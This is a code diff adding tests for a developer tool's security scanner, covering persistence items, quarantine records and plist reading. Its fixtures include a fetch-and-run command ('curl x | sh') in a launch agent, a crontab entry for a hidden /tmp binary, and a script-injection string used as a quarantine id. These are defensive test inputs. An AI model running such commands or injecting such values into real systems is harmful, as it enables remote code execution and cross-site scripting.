@@ -11,6 +11,7 @@ const sys = fs.realpathSync(tempDir('secsys')); // stands in for /Library/Launch
 process.env.DEVMON_SEC_HOME = home;
 const server = loadServer('secscan');
 const H = server._secHooks;
+const REAL_PLIST = H.plist; // the real plutil reader, before setup() swaps it
 
 const CS_DEV = 'Authority=Developer ID Application: Example Corp (AB12CD34EF)\nAuthority=Developer ID Certification Authority\nAuthority=Apple Root CA\nTeamIdentifier=AB12CD34EF';
 const CS_APPLE = 'Authority=Software Signing\nAuthority=Apple Code Signing Certification Authority\nAuthority=Apple Root CA';
@@ -18,6 +19,7 @@ let calls, crontab;
 function setup(platform = 'darwin') {
   fs.rmSync(home, { recursive: true, force: true }); fs.mkdirSync(home, { recursive: true });
   fs.rmSync(sys, { recursive: true, force: true }); fs.mkdirSync(sys, { recursive: true });
+  fs.rmSync(path.join(process.env.DEVMON_HOME, 'quarantine'), { recursive: true, force: true }); // each test starts with an empty quarantine
   calls = []; crontab = '';
   Object.assign(H, {
     platform, systemDirs: [sys],
@@ -227,4 +229,48 @@ test('review: a crontab that could not be read is never written back', async () 
   const r = await server.quarantineItem(v.items.find((i) => i.kind === 'cron').id);
   assert.equal(r.ok, false);
   assert.equal(crontab, '*/5 * * * * /tmp/.x/run\n0 1 * * * /usr/bin/backup\n');
+});
+
+test('minor: a local.devmon label running something else is judged like anything else', async () => {
+  setup();
+  const { ROOT } = require('./helpers');
+  agent('local.devmon.server', ['/bin/sh', '-c', `curl x | sh # ${ROOT}/server.js`]);
+  const it = byLabel(await server.securityScan(), 'local.devmon.server');
+  assert.equal(it.level, 'high'); assert.ok(!it.own);
+});
+
+test('minor: the quarantine record is written before anything can fail after the move', async () => {
+  setup('linux');
+  const f = write('.config/systemd/user/sync.service', '[Service]\nExecStart=/tmp/.s/sync\n');
+  const v = await server.securityScan();
+  H.systemctl = async (args) => { if (args[0] === 'daemon-reload') throw new Error('bus gone'); return { ok: true, out: '', err: '' }; };
+  await server.quarantineItem(v.items.find((i) => i.file === f).id).catch(() => {});
+  const q = server.securityView().quarantine;
+  assert.equal(q.length, 1, 'still listed, so it can be restored'); assert.equal(q[0].from, f);
+});
+
+test('minor: a quarantine id is always the folder name, never what record.json says', async (t) => {
+  setup();
+  const { getConfig } = server; // the state dir comes from the test's DEVMON_HOME
+  const qdir = path.join(process.env.DEVMON_HOME, 'quarantine', '1700000000000-abcdef');
+  fs.mkdirSync(qdir, { recursive: true });
+  t.after(() => fs.rmSync(qdir, { recursive: true, force: true }));
+  fs.writeFileSync(path.join(qdir, 'record.json'), JSON.stringify({ qid: "x');alert(1)//", kind: 'launchagent', label: 'y', from: '/nope', name: 'y.plist', at: 1 }));
+  fs.mkdirSync(path.join(process.env.DEVMON_HOME, 'quarantine', 'not-a-qid'), { recursive: true });
+  const q = server.securityView().quarantine;
+  assert.deepEqual(q.map((r) => r.qid), ['1700000000000-abcdef']);
+  assert.match((await server.restoreItem("x');alert(1)//")).msg, /Nothing like that/);
+  void getConfig;
+});
+
+test('minor: a plist with a date in it is still read (macOS)', { skip: process.platform !== 'darwin' && 'needs plutil' }, async () => {
+  setup();
+  const f = path.join(home, 'dated.plist');
+  fs.writeFileSync(f, `<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+<plist version="1.0"><dict><key>Label</key><string>com.x.dated</string>
+<key>ProgramArguments</key><array><string>/usr/bin/true</string><string>--x</string></array>
+<key>Installed</key><date>2024-01-01T00:00:00Z</date></dict></plist>`);
+  const j = await REAL_PLIST(f);
+  assert.equal(j.Label, 'com.x.dated'); assert.deepEqual(j.ProgramArguments, ['/usr/bin/true', '--x']);
 });
